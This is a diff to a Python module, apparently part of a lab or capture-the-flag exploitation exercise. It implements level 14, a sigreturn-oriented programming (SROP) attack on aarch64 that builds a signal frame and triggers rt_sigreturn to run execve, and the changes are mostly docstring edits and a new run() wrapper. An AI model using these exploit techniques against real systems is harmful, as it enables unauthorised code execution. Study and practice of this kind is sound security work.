@@ -1,5 +1,6 @@
-"""SROP（14）"""
-from .common import *  # noqa: F401,F403 —— 定数・起動・checksec・リークはここから
+"""SROP。rt_sigreturn で全レジスタを復元して execve（Lv14）。"""
+
+from .common import *  # noqa: F401,F403
 
 def sigframe_aarch64(pc: int, sp: int, regs: dict) -> bytes:
     """aarch64 の rt_sigframe を組む（カーネルが実際に積むフレームをダンプして確定した配置）。
@@ -24,7 +25,6 @@ def sigframe_aarch64(pc: int, sp: int, regs: dict) -> bytes:
     f[592:596] = p32(0x46508001)            # fpsimd_context.magic
     f[596:600] = p32(528)                   # fpsimd_context.size
     return bytes(f)
-
 
 def run_level14() -> bool:
     """SROP。x8 = 139 で rt_sigreturn を呼び、フレームから x0/x1/x2/x8/pc を復元して execve。"""
@@ -73,3 +73,7 @@ def run_level14() -> bool:
         print(out[-150:])
         return "PWNED_ROP_AARCH64" in out
     return False
+
+
+def run() -> bool:
+    return run_level14()
